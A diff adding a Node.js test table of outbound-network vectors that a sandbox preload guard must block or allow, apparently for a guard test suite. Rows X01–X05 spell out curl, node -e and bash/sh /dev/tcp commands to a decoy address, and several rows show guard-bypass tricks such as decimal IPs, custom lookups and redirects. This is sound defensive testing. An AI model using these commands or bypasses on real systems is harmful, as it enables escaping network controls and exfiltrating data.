@@ -1,0 +1,386 @@
+// Guard support (kun test): TABELLEN over alle utgående vektorer preloaden skal stoppe (og noen loopback-former den skal slippe gjennom).
+// Delt av probe-skriptet (egress-matrix-probe.mjs, kjører radene under den ekte preloaden i en ekte ManagedProcess) og vakten
+// (test/guard/egress-matrix.guard.test.ts, som leser forventningene). Mål er kun RFC 5737-adresser (192.0.2.1 med unike porter) og `.invalid`-navn:
+// i en privat nettverks-navnerom med lokkeduer (se runbooken) treffer en vektor som IKKE er stoppet en lokkedue, og det er beviset på at raden er ekte.
+//   kind "blocked"   = må avvises med ESYSEGRESS OG gi minst én loggført `egress_blocked`-hendelse som matcher `expect`.
+//   kind "connected" = må lykkes, og ingen `egress_blocked`.
+//   kind "passes"    = må IKKE avvises av preloaden (klassifisering; selve forbindelsen kan feile, f.eks. uten IPv6), og ingen `egress_blocked`.
+//   kind "rewritten" = lytting uten vert: må ende på 127.0.0.1 og gi `listen_rewritten`.
+import { execFile, execFileSync, exec, execSync, fork, spawn, spawnSync } from "node:child_process";
+import dgram from "node:dgram";
+import dns, { lookup as namedLookup, resolve4 as namedResolve4 } from "node:dns";
+import { lookup as namedPromisesLookup } from "node:dns/promises";
+import { mkdirSync, mkdtempSync, symlinkSync } from "node:fs";
+import http from "node:http";
+import http2 from "node:http2";
+import https from "node:https";
+import { createRequire } from "node:module";
+import net from "node:net";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import tls from "node:tls";
+import { Worker } from "node:worker_threads";
+
+export const DECOY = "192.0.2.1";
+
+const connectOutcome = (socket) =>
+  new Promise((resolve, reject) => {
+    socket.once("connect", () => {
+      socket.destroy();
+      resolve("connected");
+    });
+    socket.once("error", reject);
+  });
+
+const httpOutcome = (mod, options) =>
+  new Promise((resolve, reject) => {
+    const req = mod.request(options, (res) => {
+      res.resume();
+      resolve("responded");
+    });
+    req.once("error", reject);
+    req.end();
+  });
+
+const wsOutcome = (ws) =>
+  new Promise((resolve, reject) => {
+    if (typeof ws.addEventListener === "function") {
+      ws.addEventListener("open", () => resolve("open"));
+      ws.addEventListener("error", (e) => reject((e && e.error) || Object.assign(new Error("ws_error"), { code: "WS_ERROR" })));
+    } else {
+      ws.on("open", () => resolve("open"));
+      ws.on("error", reject);
+    }
+  });
+
+const callbackOutcome = (call) => new Promise((resolve, reject) => call((error) => (error ? reject(error) : resolve("resolved"))));
+
+const dgramSend = (socket, ...args) =>
+  new Promise((resolve, reject) =>
+    socket.send(Buffer.from("x"), ...args, (error) => {
+      socket.close();
+      if (error) reject(error);
+      else resolve("sent");
+    })
+  );
+
+const listenOutcome = (server, ...args) =>
+  new Promise((resolve, reject) => {
+    server.once("error", reject);
+    server.listen(...args, () => {
+      const address = server.address();
+      server.close();
+      resolve(`listening:${address && typeof address === "object" ? address.address : String(address)}`);
+    });
+  });
+
+const workerOutcome = (file, options) =>
+  new Promise((resolve, reject) => {
+    const worker = new Worker(file, options);
+    worker.once("message", (message) => {
+      void worker.terminate();
+      if (message.result === "connected") resolve("connected");
+      else reject(Object.assign(new Error(`worker_error:${message.code}`), { code: message.code }));
+    });
+    worker.once("error", reject);
+  });
+
+const bindingThrows = (name) => () => process.binding(name);
+
+// Hver funksjon på de fire dns-flatene UNNTATT en eksplisitt liste over det som ikke slår opp noe. En funksjon en nyere node legger til havner i
+// feiende kall, og feiler vakten til noen har vurdert den (enten blokkert i preloaden eller satt på listen med begrunnelse).
+const DNS_NOT_QUERIES = new Set(["constructor", "Resolver", "promises", "lookup", "lookupService", "getServers", "setServers", "setLocalAddress", "cancel", "setDefaultResultOrder", "getDefaultResultOrder"]);
+const rejectedByPreload = (error) => Boolean(error && (error.code === "ESYSEGRESS" || /sys_egress_blocked/.test(String(error.message))));
+async function dnsSweep() {
+  const surfaces = [
+    ["dns", dns, false],
+    ["dns.promises", dns.promises, true],
+    ["dns.Resolver", new dns.Resolver(), false],
+    ["dns.promises.Resolver", new dns.promises.Resolver(), true]
+  ];
+  const out = [];
+  for (const [label, target, promises] of surfaces) {
+    const names = new Set();
+    for (let object = target; object && object !== Object.prototype; object = Object.getPrototypeOf(object)) for (const name of Object.getOwnPropertyNames(object)) names.add(name);
+    for (const fn of [...names].sort()) {
+      if (typeof target[fn] !== "function" || DNS_NOT_QUERIES.has(fn)) continue;
+      const host = fn === "reverse" ? "192.0.2.14" : `sweep-${label.replace(/\W/g, "")}-${fn}.matrix.invalid`.toLowerCase();
+      let blocked = false;
+      try {
+        if (promises) await target[fn](host);
+        else await new Promise((resolve, reject) => target[fn](host, (error, result) => (error ? reject(error) : resolve(result))));
+      } catch (error) {
+        blocked = rejectedByPreload(error);
+      }
+      out.push({ fn: `${label}.${fn}`, blocked });
+    }
+  }
+  return JSON.stringify(out);
+}
+
+/** Opprettes av proben FØR radene kjøres: loopback-tjener, unix-tjenere inne i/utenfor harnessens rot, symlenke ut av roten. */
+export async function setupContext({ voicePkg, systemPkg, unixRoot, workerFile }) {
+  const ctx = { voicePkg, systemPkg, unixRoot, workerFile, servers: [] };
+  const httpServer = http.createServer((_req, res) => res.end("ok"));
+  await new Promise((resolve) => httpServer.listen(0, "127.0.0.1", resolve));
+  ctx.port = httpServer.address().port;
+  ctx.servers.push(httpServer);
+  const redirector = http.createServer((_req, res) => {
+    res.writeHead(302, { location: `http://${DECOY}:7018/` });
+    res.end();
+  });
+  await new Promise((resolve) => redirector.listen(0, "127.0.0.1", resolve));
+  ctx.redirectPort = redirector.address().port;
+  ctx.servers.push(redirector);
+  const outside = mkdtempSync(join(tmpdir(), "sys-matrix-outside-"));
+  const inside = join(unixRoot, "matrix-inside");
+  mkdirSync(inside, { recursive: true });
+  ctx.outsideSock = join(outside, "s.sock");
+  ctx.insideSock = join(inside, "s.sock");
+  ctx.escapeLink = join(inside, "escape.sock");
+  for (const path of [ctx.outsideSock, ctx.insideSock]) {
+    const server = http.createServer((_req, res) => res.end("ok"));
+    await new Promise((resolve) => server.listen(path, resolve));
+    ctx.servers.push(server);
+  }
+  symlinkSync(ctx.outsideSock, ctx.escapeLink);
+  return ctx;
+}
+
+export function closeContext(ctx) {
+  for (const server of ctx.servers) server.close();
+}
+
+const nameOf = (n) => `v-${n}.matrix.invalid`;
+
+/** Radene. `expect` = delmengde av feltene i den loggførte hendelsen (sammenlignet som strenger). */
+export const VECTORS = [
+  // ---- TCP / tls / http / http2 / websocket --------------------------------------------------------------------------------------
+  { id: "T01", name: "fetch_global_ip", kind: "blocked", expect: { via: "fetch", host: DECOY, port: "7001" }, run: async () => (await fetch(`http://${DECOY}:7001/`)).status },
+  { id: "T02", name: "http_request", kind: "blocked", expect: { via: "net", host: DECOY, port: "7002" }, run: () => httpOutcome(http, { host: DECOY, port: 7002, path: "/" }) },
+  { id: "T03", name: "https_request", kind: "blocked", expect: { via: "net", host: DECOY, port: "7003" }, run: () => httpOutcome(https, { host: DECOY, port: 7003, path: "/", rejectUnauthorized: false }) },
+  { id: "T04", name: "net_connect_options", kind: "blocked", expect: { via: "net", host: DECOY, port: "7004" }, run: () => connectOutcome(net.connect({ host: DECOY, port: 7004 })) },
+  { id: "T05", name: "net_connect_positional", kind: "blocked", expect: { via: "net", host: DECOY, port: "7005" }, run: () => connectOutcome(net.connect(7005, DECOY)) },
+  { id: "T06", name: "net_socket_connect", kind: "blocked", expect: { via: "net", host: DECOY, port: "7006" }, run: () => connectOutcome(new net.Socket().connect(7006, DECOY)) },
+  {
+    id: "T07", name: "net_connect_localhost_custom_lookup", kind: "blocked", expect: { via: "net", host: "localhost", port: "7007", note: "custom_lookup" },
+    run: () => connectOutcome(net.connect({ host: "localhost", port: 7007, lookup: (_h, o, cb) => (o && o.all ? cb(null, [{ address: DECOY, family: 4 }]) : cb(null, DECOY, 4)) }))
+  },
+  {
+    id: "T08", name: "http_request_localhost_custom_lookup", kind: "blocked", expect: { via: "net", host: "localhost", port: "7008", note: "custom_lookup" },
+    run: () => httpOutcome(http, { host: "localhost", port: 7008, path: "/", lookup: (_h, o, cb) => (o && o.all ? cb(null, [{ address: DECOY, family: 4 }]) : cb(null, DECOY, 4)) })
+  },
+  { id: "T09", name: "tls_connect", kind: "blocked", expect: { via: "net", host: DECOY, port: "7009" }, run: () => connectOutcome(tls.connect({ host: DECOY, port: 7009, rejectUnauthorized: false })) },
+  {
+    id: "T10", name: "http2_connect", kind: "blocked", expect: { via: "net", host: DECOY, port: "7010" },
+    // node pakker en socket uten OS-håndtak inn i en JSStreamSocket og melder `connect` på sesjonen like før feilen kommer: «tilkoblet» regnes først
+    // som sant når sesjonen har holdt seg åpen i et sekund uten feil.
+    run: () =>
+      new Promise((resolve, reject) => {
+        const session = http2.connect(`http://${DECOY}:7010`);
+        let timer;
+        session.once("connect", () => {
+          timer = setTimeout(() => {
+            session.destroy();
+            resolve("connected");
+          }, 1_000);
+        });
+        session.once("error", (error) => {
+          clearTimeout(timer);
+          reject(error);
+        });
+        session.once("close", () => {
+          clearTimeout(timer);
+          resolve("closed");
+        });
+      })
+  },
+  // undici kaster årsaken til en mislykket WebSocket-håndhilsen og gir bare «Received network error or non-101 status code»: feilen kan ikke
+  // kjennes igjen (opaque), men den loggførte hendelsen kan, og at forbindelsen aldri lykkes.
+  { id: "T11", name: "websocket_global", kind: "blocked", opaque: true, expect: { via: "net", host: DECOY, port: "7017" }, run: () => wsOutcome(new globalThis.WebSocket(`ws://${DECOY}:7017/`)) },
+  {
+    id: "T12", name: "fetch_redirect_from_loopback", kind: "blocked", expect: { via: "net", host: DECOY, port: "7018" },
+    run: async (ctx) => (await fetch(`http://127.0.0.1:${ctx.redirectPort}/`)).status
+  },
+  { id: "T13", name: "net_connect_ipv4_mapped", kind: "blocked", expect: { via: "net", host: `::ffff:${DECOY}`, port: "7019" }, run: () => connectOutcome(net.connect({ host: `::ffff:${DECOY}`, port: 7019 })) },
+  // 3221225985 = 192.0.2.1 som ett desimaltall: getaddrinfo godtar det, så uten sperre ville forbindelsen gått til lokkeduen.
+  { id: "T14", name: "net_connect_decimal_ip", kind: "blocked", expect: { via: "net", host: "3221225985", port: "7020" }, run: () => connectOutcome(net.connect({ host: "3221225985", port: 7020 })) },
+  { id: "T15", name: "net_connect_127_prefix_name", kind: "blocked", expect: { via: "net", host: "127.0.0.1.matrix.invalid", port: "7021" }, run: () => connectOutcome(net.connect({ host: "127.0.0.1.matrix.invalid", port: 7021 })) },
+  { id: "T16", name: "net_connect_hostname", kind: "blocked", expect: { via: "net", host: "net-rogue.invalid", port: "80" }, run: () => connectOutcome(net.connect({ host: "net-rogue.invalid", port: 80 })) },
+  {
+    id: "T17", name: "ws_package_client", kind: "blocked", expect: { via: "net", host: "ws-rogue.invalid" },
+    run: (ctx) => {
+      const WS = createRequire(ctx.voicePkg)("ws");
+      return wsOutcome(new WS("wss://ws-rogue.invalid/socket"));
+    }
+  },
+  {
+    id: "T18", name: "pg_foreign_host", kind: "blocked", expect: { via: "net", host: DECOY, port: "7022" },
+    run: async (ctx) => {
+      const { Client } = createRequire(ctx.systemPkg)("pg");
+      const client = new Client({ host: DECOY, port: 7022, user: "u", password: "p", database: "d", connectionTimeoutMillis: 3000 });
+      client.on("error", () => undefined);
+      await client.connect();
+      return "connected";
+    }
+  },
+  { id: "T19", name: "fetch_unknown_host", kind: "blocked", expect: { via: "fetch", host: "example.invalid" }, run: async () => (await fetch("https://example.invalid/path?x=1")).status },
+  { id: "T20", name: "fetch_known_unfaked_vendor", kind: "blocked", expect: { via: "fetch", host: "slack.com", method: "POST" }, run: async () => (await fetch("https://slack.com/api/auth.test", { method: "POST" })).status },
+  // En leverandørtabell slått opp via prototypekjeden ville ruttet disse til FakeWorld i stedet for å blokkere dem.
+  { id: "T21", name: "fetch_host_constructor", kind: "blocked", expect: { via: "fetch", host: "constructor" }, run: async () => (await fetch("https://constructor/x")).status },
+  { id: "T22", name: "fetch_host___proto__", kind: "blocked", expect: { via: "fetch", host: "__proto__" }, run: async () => (await fetch("https://__proto__/x")).status },
+  {
+    // Tokens i en blokkert sti må aldri havne i loggen: bot-token og lange segmenter redigeres. Tokenet settes sammen i kjøretid.
+    id: "T23", name: "fetch_path_redaction", kind: "blocked", expect: { via: "fetch", host: "redact.matrix.invalid", path: "/bot<redacted>/<redacted>/getMe" },
+    run: async () => (await fetch(`https://redact.matrix.invalid/${["bot", "1234567890", ":", "Q".repeat(35)].join("")}/${"z".repeat(30)}/getMe?k=${"y".repeat(20)}`)).status
+  },
+  // ---- unix-sokler: kun under harnessens rot ---------------------------------------------------------------------------------------
+  { id: "U01", name: "unix_socket_outside_root", kind: "blocked", expect: { via: "unix" }, run: (ctx) => connectOutcome(net.connect({ path: ctx.outsideSock })) },
+  { id: "U02", name: "http_socketPath_outside_root", kind: "blocked", expect: { via: "unix" }, run: (ctx) => httpOutcome(http, { socketPath: ctx.outsideSock, path: "/" }) },
+  { id: "U03", name: "unix_symlink_out_of_root", kind: "blocked", expect: { via: "unix" }, run: (ctx) => connectOutcome(net.connect({ path: ctx.escapeLink })) },
+  { id: "U04", name: "unix_abstract_namespace", kind: "blocked", expect: { via: "unix", host: "\u0000sys-matrix-abstract" }, run: () => connectOutcome(net.connect({ path: "\u0000sys-matrix-abstract" })) },
+  { id: "U05", name: "unix_socket_inside_root", kind: "connected", run: (ctx) => connectOutcome(net.connect({ path: ctx.insideSock })) },
+  { id: "U06", name: "http_socketPath_inside_root", kind: "connected", run: (ctx) => httpOutcome(http, { socketPath: ctx.insideSock, path: "/" }) },
+  // ---- lytting: tom/uspesifisert vert blir 127.0.0.1 ------------------------------------------------------------------------------
+  { id: "L01", name: "listen_port_only", kind: "rewritten", expect: { via: "listen", host: "(unspecified)", to: "127.0.0.1" }, run: () => listenOutcome(http.createServer(), 0) },
+  { id: "L02", name: "listen_ipv4_unspecified", kind: "rewritten", expect: { via: "listen", host: "0.0.0.0", to: "127.0.0.1" }, run: () => listenOutcome(http.createServer(), 0, "0.0.0.0") },
+  { id: "L03", name: "listen_ipv6_unspecified", kind: "rewritten", expect: { via: "listen", host: "::", to: "127.0.0.1" }, run: () => listenOutcome(http.createServer(), 0, "::") },
+  { id: "L04", name: "listen_options_object", kind: "rewritten", expect: { via: "listen", host: "(unspecified)", to: "127.0.0.1" }, run: () => listenOutcome(http.createServer(), { port: 0 }) },
+  { id: "L05", name: "listen_empty_host", kind: "rewritten", expect: { via: "listen", host: "(unspecified)", to: "127.0.0.1" }, run: () => listenOutcome(http.createServer(), 0, "") },
+  { id: "L06", name: "listen_backlog_form", kind: "rewritten", expect: { via: "listen", host: "0.0.0.0", to: "127.0.0.1" }, run: () => listenOutcome(http.createServer(), 0, "0.0.0.0", 511) },
+  { id: "L07", name: "listen_callback_only", kind: "rewritten", expect: { via: "listen", host: "(unspecified)", to: "127.0.0.1" }, run: () => listenOutcome(net.createServer()) },
+  { id: "L08", name: "listen_explicit_non_loopback", kind: "blocked", expect: { via: "listen", host: "192.0.2.77" }, run: () => listenOutcome(http.createServer(), 0, "192.0.2.77") },
+  { id: "L09", name: "listen_explicit_loopback", kind: "connected", run: () => listenOutcome(http.createServer(), 0, "127.0.0.1").then((r) => (r === "listening:127.0.0.1" ? r : Promise.reject(new Error(r)))) },
+  { id: "L10", name: "listen_localhost_name", kind: "passes", run: () => listenOutcome(http.createServer(), 0, "localhost") },
+  // ---- udp --------------------------------------------------------------------------------------------------------------------
+  { id: "D01", name: "dgram_send_direct", kind: "blocked", expect: { via: "dgram", host: DECOY, port: "7140" }, run: () => dgramSend(dgram.createSocket("udp4"), 7140, DECOY) },
+  {
+    id: "D02", name: "dgram_connect_then_send", kind: "blocked", expect: { via: "dgram", host: DECOY, port: "7141" },
+    run: () =>
+      new Promise((resolve, reject) => {
+        const socket = dgram.createSocket("udp4");
+        socket.once("error", reject);
+        socket.connect(7141, DECOY, (error) => {
+          if (error) return reject(error);
+          socket.send(Buffer.from("x"), (sendError) => {
+            socket.close();
+            return sendError ? reject(sendError) : resolve("sent");
+          });
+        });
+      })
+  },
+  {
+    id: "D03", name: "dgram_localhost_custom_lookup", kind: "blocked", expect: { via: "dgram", host: DECOY, note: "resolved_from_name" },
+    run: () => dgramSend(dgram.createSocket({ type: "udp4", lookup: (_h, _family, cb) => cb(null, DECOY, 4) }), 7142, "localhost")
+  },
+  { id: "D04", name: "dgram_send_string_port", kind: "blocked", expect: { via: "dgram", host: DECOY, port: "7143" }, run: () => dgramSend(dgram.createSocket("udp4"), "7143", DECOY) },
+  { id: "D05", name: "dgram_send_offset_length_form", kind: "blocked", expect: { via: "dgram", host: DECOY, port: "7144" }, run: () => dgramSend(dgram.createSocket("udp4"), 0, 1, 7144, DECOY) },
+  { id: "D06", name: "dgram_send_hostname", kind: "blocked", expect: { via: "dgram", host: "udp-rogue.matrix.invalid", port: "7145" }, run: () => dgramSend(dgram.createSocket("udp4"), 7145, "udp-rogue.matrix.invalid") },
+  {
+    id: "D07", name: "dgram_connect_callback_error", kind: "blocked", expect: { via: "dgram", host: DECOY, port: "7146" },
+    run: () =>
+      new Promise((resolve, reject) => {
+        const socket = dgram.createSocket("udp4");
+        socket.once("error", reject);
+        socket.connect(7146, DECOY, (error) => {
+          socket.close();
+          return error ? reject(error) : resolve("connected");
+        });
+      })
+  },
+  { id: "D08", name: "dgram_send_loopback_string_port", kind: "connected", run: () => dgramSend(dgram.createSocket("udp4"), "9", "127.0.0.1") },
+  { id: "D09", name: "dgram_send_localhost_name", kind: "passes", run: () => dgramSend(dgram.createSocket("udp4"), 9, "localhost") },
+  // ---- dns (ett unikt navn per rad) ---------------------------------------------------------------------------------------------
+  { id: "N01", name: "dns_lookup_callback", kind: "blocked", expect: { via: "dns", host: nameOf("n01") }, run: () => callbackOutcome((cb) => dns.lookup(nameOf("n01"), (e) => cb(e))) },
+  { id: "N02", name: "dns_lookup_options_callback", kind: "blocked", expect: { via: "dns", host: nameOf("n02") }, run: () => callbackOutcome((cb) => dns.lookup(nameOf("n02"), { all: true }, (e) => cb(e))) },
+  { id: "N03", name: "dns_promises_lookup", kind: "blocked", expect: { via: "dns", host: nameOf("n03") }, run: async () => Boolean(await dns.promises.lookup(nameOf("n03"))) },
+  { id: "N04", name: "dns_resolve4_callback", kind: "blocked", expect: { via: "dns", host: nameOf("n04") }, run: () => callbackOutcome((cb) => dns.resolve4(nameOf("n04"), (e) => cb(e))) },
+  { id: "N05", name: "dns_resolve_generic", kind: "blocked", expect: { via: "dns", host: nameOf("n05") }, run: () => callbackOutcome((cb) => dns.resolve(nameOf("n05"), "A", (e) => cb(e))) },
+  { id: "N06", name: "dns_Resolver_instance", kind: "blocked", expect: { via: "dns", host: nameOf("n06") }, run: () => callbackOutcome((cb) => new dns.Resolver().resolve4(nameOf("n06"), (e) => cb(e))) },
+  { id: "N07", name: "dns_promises_Resolver_instance", kind: "blocked", expect: { via: "dns", host: nameOf("n07") }, run: async () => Boolean(await new dns.promises.Resolver().resolve4(nameOf("n07"))) },
+  { id: "N08", name: "dns_promises_resolve4", kind: "blocked", expect: { via: "dns", host: nameOf("n08") }, run: async () => Boolean(await dns.promises.resolve4(nameOf("n08"))) },
+  { id: "N09", name: "dns_lookupService_callback", kind: "blocked", expect: { via: "dns", host: "192.0.2.9" }, run: () => callbackOutcome((cb) => dns.lookupService("192.0.2.9", 80, (e) => cb(e))) },
+  { id: "N10", name: "dns_promises_lookupService", kind: "blocked", expect: { via: "dns", host: "192.0.2.10" }, run: async () => Boolean(await dns.promises.lookupService("192.0.2.10", 80)) },
+  { id: "N11", name: "named_import_dns_lookup", kind: "blocked", expect: { via: "dns", host: nameOf("n11") }, run: () => callbackOutcome((cb) => namedLookup(nameOf("n11"), (e) => cb(e))) },
+  { id: "N12", name: "named_import_dns_promises_lookup", kind: "blocked", expect: { via: "dns", host: nameOf("n12") }, run: async () => Boolean(await namedPromisesLookup(nameOf("n12"))) },
+  { id: "N13", name: "named_import_dns_resolve4", kind: "blocked", expect: { via: "dns", host: nameOf("n13") }, run: () => callbackOutcome((cb) => namedResolve4(nameOf("n13"), (e) => cb(e))) },
+  { id: "N14", name: "dns_resolveCaa", kind: "blocked", expect: { via: "dns", host: nameOf("n14") }, run: () => callbackOutcome((cb) => dns.resolveCaa(nameOf("n14"), (e) => cb(e))) },
+  { id: "N15", name: "dns_resolveTlsa", kind: "blocked", expect: { via: "dns", host: nameOf("n15") }, run: () => callbackOutcome((cb) => dns.resolveTlsa(nameOf("n15"), (e) => cb(e))) },
+  { id: "N16", name: "dns_promises_resolveCaa", kind: "blocked", expect: { via: "dns", host: nameOf("n16") }, run: async () => Boolean(await dns.promises.resolveCaa(nameOf("n16"))) },
+  { id: "N17", name: "dns_resolveTxt", kind: "blocked", expect: { via: "dns", host: nameOf("n17") }, run: () => callbackOutcome((cb) => dns.resolveTxt(nameOf("n17"), (e) => cb(e))) },
+  { id: "N18", name: "dns_reverse", kind: "blocked", expect: { via: "dns", host: "192.0.2.11" }, run: () => callbackOutcome((cb) => dns.reverse("192.0.2.11", (e) => cb(e))) },
+  { id: "N19", name: "dns_resolveAny", kind: "blocked", expect: { via: "dns", host: nameOf("n19") }, run: () => callbackOutcome((cb) => dns.resolveAny(nameOf("n19"), (e) => cb(e))) },
+  { id: "N20", name: "dns_resolveMx", kind: "blocked", expect: { via: "dns", host: nameOf("n20") }, run: () => callbackOutcome((cb) => dns.resolveMx(nameOf("n20"), (e) => cb(e))) },
+  { id: "N21", name: "dns_resolveSrv", kind: "blocked", expect: { via: "dns", host: nameOf("n21") }, run: () => callbackOutcome((cb) => dns.resolveSrv(nameOf("n21"), (e) => cb(e))) },
+  { id: "N22", name: "dns_lookup_127_prefix_name", kind: "blocked", expect: { via: "dns", host: "127.0.0.1.matrix.invalid" }, run: () => callbackOutcome((cb) => dns.lookup("127.0.0.1.matrix.invalid", (e) => cb(e))) },
+  { id: "N23", name: "dns_Resolver_instance_resolveTlsa", kind: "blocked", expect: { via: "dns", host: nameOf("n23") }, run: () => callbackOutcome((cb) => new dns.Resolver().resolveTlsa(nameOf("n23"), (e) => cb(e))) },
+  { id: "N24", name: "dns_promises_Resolver_instance_resolveTxt", kind: "blocked", expect: { via: "dns", host: nameOf("n24") }, run: async () => Boolean(await new dns.promises.Resolver().resolveTxt(nameOf("n24"))) },
+  { id: "N25", name: "dns_surface_sweep", kind: "sweep", run: () => dnsSweep() },
+  // ---- prosesser ----------------------------------------------------------------------------------------------------------------
+  {
+    id: "X01", name: "spawn_curl", kind: "blocked", expect: { via: "spawn", host: "curl" },
+    run: () => new Promise((resolve, reject) => {
+      const child = spawn("curl", ["-s", "-m", "2", `http://${DECOY}:7012/`], { stdio: "ignore" });
+      child.once("error", reject);
+      child.once("close", () => resolve("closed"));
+    })
+  },
+  {
+    id: "X02", name: "spawn_node_dash_e", kind: "blocked", expect: { via: "spawn", host: "node" },
+    run: () => new Promise((resolve, reject) => {
+      const child = spawn(process.execPath, ["-e", `require('net').connect(7013,'${DECOY}').on('error',()=>{})`], { stdio: "ignore" });
+      child.once("error", reject);
+      child.once("close", () => resolve("closed"));
+    })
+  },
+  {
+    id: "X03", name: "execFile_bash_dev_tcp", kind: "blocked", expect: { via: "spawn", host: "bash:exec" },
+    run: () => callbackOutcome((cb) => execFile("bash", ["-c", `exec 3<>/dev/tcp/${DECOY}/7014 && echo hi >&3`], { timeout: 3000 }, (e) => cb(e)))
+  },
+  {
+    id: "X04", name: "spawn_sh_dash_c_dev_tcp", kind: "blocked", expect: { via: "spawn", host: "sh:echo" },
+    run: () => new Promise((resolve, reject) => {
+      const child = spawn("sh", ["-c", `echo > /dev/tcp/${DECOY}/7015`], { stdio: "ignore" });
+      child.once("error", reject);
+      child.once("close", () => resolve("closed"));
+    })
+  },
+  { id: "X05", name: "exec_shell_string", kind: "blocked", expect: { via: "spawn", host: "sh:sys-matrix-exec" }, run: () => callbackOutcome((cb) => exec(`sys-matrix-exec http://${DECOY}:7016/`, (e) => cb(e))) },
+  { id: "X06", name: "spawnSync", kind: "blocked", expect: { via: "spawn", host: "sys-matrix-spawnsync" }, run: () => spawnSync("sys-matrix-spawnsync", ["x"]).status ?? "done" },
+  { id: "X07", name: "execSync", kind: "blocked", expect: { via: "spawn", host: "sh:sys-matrix-execsync" }, run: () => execSync("sys-matrix-execsync --flag", { stdio: "ignore" }) },
+  { id: "X08", name: "execFileSync", kind: "blocked", expect: { via: "spawn", host: "sys-matrix-execfilesync" }, run: () => execFileSync("sys-matrix-execfilesync", ["x"], { stdio: "ignore" }) },
+  { id: "X09", name: "fork_file", kind: "blocked", expect: { via: "spawn", host: "node" }, run: (ctx) => { fork(ctx.workerFile, [], { stdio: "ignore" }); return "forked"; } },
+  { id: "X10", name: "default_import_child_process_spawn", kind: "blocked", expect: { via: "spawn", host: "sys-matrix-defaultimport" }, run: async () => (await import("node:child_process")).default.spawn("sys-matrix-defaultimport", []) },
+  // ---- worker-tråder ------------------------------------------------------------------------------------------------------------
+  { id: "W01", name: "worker_file_default_execArgv", kind: "blocked", expect: { via: "net", host: DECOY, port: "7030" }, run: (ctx) => workerOutcome(ctx.workerFile, { workerData: { host: DECOY, port: 7030 } }) },
+  { id: "W02", name: "worker_file_empty_execArgv", kind: "blocked", expect: { via: "net", host: DECOY, port: "7031" }, run: (ctx) => workerOutcome(ctx.workerFile, { execArgv: [], workerData: { host: DECOY, port: 7031 } }) },
+  { id: "W03", name: "worker_file_custom_execArgv", kind: "blocked", expect: { via: "net", host: DECOY, port: "7032" }, run: (ctx) => workerOutcome(ctx.workerFile, { execArgv: ["--no-warnings"], workerData: { host: DECOY, port: 7032 } }) },
+  { id: "W04", name: "worker_eval", kind: "blocked", expect: { via: "worker", host: "eval" }, run: () => new Worker(`require('net').connect(7033,'${DECOY}')`, { eval: true }) },
+  { id: "W05", name: "worker_data_url", kind: "blocked", expect: { via: "worker", host: "data-url" }, run: () => new Worker(new URL("data:text/javascript,console.log(1)")) },
+  // ---- native bindinger ---------------------------------------------------------------------------------------------------------
+  ...["tcp_wrap", "udp_wrap", "cares_wrap", "pipe_wrap", "tls_wrap", "process_wrap", "spawn_sync"].map((binding, i) => ({
+    id: `B0${i + 1}`, name: `process_binding_${binding}`, kind: "blocked", expect: { via: "binding", host: binding }, run: bindingThrows(binding)
+  })),
+  { id: "B08", name: "process_binding_constants_control", kind: "passes", run: () => Boolean(process.binding("constants")) },
+  // ---- loopback som MÅ slippe gjennom (klassifisering) ----------------------------------------------------------------------------
+  { id: "C01", name: "fetch_loopback_ip", kind: "connected", run: async (ctx) => (await fetch(`http://127.0.0.1:${ctx.port}/`)).status },
+  { id: "C02", name: "fetch_localhost", kind: "connected", run: async (ctx) => (await fetch(`http://localhost:${ctx.port}/`)).status },
+  { id: "C03", name: "fetch_localhost_uppercase", kind: "passes", run: async (ctx) => (await fetch(`http://LOCALHOST:${ctx.port}/`)).status },
+  { id: "C04", name: "fetch_bracketed_ipv6_loopback", kind: "passes", run: async (ctx) => (await fetch(`http://[::1]:${ctx.port}/`)).status },
+  { id: "C05", name: "net_connect_127_range", kind: "passes", run: (ctx) => connectOutcome(net.connect({ host: "127.1.2.3", port: ctx.port })) },
+  { id: "C06", name: "net_connect_ipv6_loopback", kind: "passes", run: (ctx) => connectOutcome(net.connect({ host: "::1", port: ctx.port })) },
+  { id: "C07", name: "net_connect_ipv6_loopback_expanded", kind: "passes", run: (ctx) => connectOutcome(net.connect({ host: "0:0:0:0:0:0:0:1", port: ctx.port })) },
+  { id: "C08", name: "net_connect_ipv4_mapped_loopback", kind: "passes", run: (ctx) => connectOutcome(net.connect({ host: "::ffff:127.0.0.1", port: ctx.port })) },
+  { id: "C09", name: "net_connect_unspecified_ipv4", kind: "passes", run: (ctx) => connectOutcome(net.connect({ host: "0.0.0.0", port: ctx.port })) },
+  { id: "C10", name: "net_connect_unspecified_ipv6", kind: "passes", run: (ctx) => connectOutcome(net.connect({ host: "::", port: ctx.port })) },
+  { id: "C11", name: "net_connect_empty_host", kind: "connected", run: (ctx) => connectOutcome(net.connect({ host: "", port: ctx.port })) },
+  { id: "C12", name: "net_connect_port_only", kind: "connected", run: (ctx) => connectOutcome(net.connect(ctx.port)) },
+  { id: "C13", name: "net_connect_localhost_name", kind: "connected", run: (ctx) => connectOutcome(net.connect({ host: "localhost", port: ctx.port })) },
+  { id: "C14", name: "net_connect_loopback_ip_with_custom_lookup", kind: "connected", run: (ctx) => connectOutcome(net.connect({ host: "127.0.0.1", port: ctx.port, lookup: () => { throw new Error("lookup_must_not_run_for_ip_literals"); } })) },
+  { id: "C15", name: "dns_promises_lookup_localhost", kind: "connected", run: async () => Boolean(await dns.promises.lookup("localhost")) },
+  { id: "C16", name: "dns_lookup_localhost_callback", kind: "connected", run: () => callbackOutcome((cb) => dns.lookup("localhost", (e) => cb(e))) },
+  { id: "C17", name: "dns_lookup_ip_literal", kind: "connected", run: () => callbackOutcome((cb) => dns.lookup("203.0.113.5", (e) => cb(e))) },
+  { id: "C18", name: "dns_promises_lookup_ip_literal", kind: "connected", run: async () => Boolean(await dns.promises.lookup("203.0.113.5")) },
+  { id: "C19", name: "dns_lookupService_loopback", kind: "passes", run: () => callbackOutcome((cb) => dns.lookupService("127.0.0.1", 80, (e) => cb(e))) },
+  { id: "C20", name: "http_request_loopback", kind: "connected", run: (ctx) => httpOutcome(http, { host: "127.0.0.1", port: ctx.port, path: "/" }) }
+];
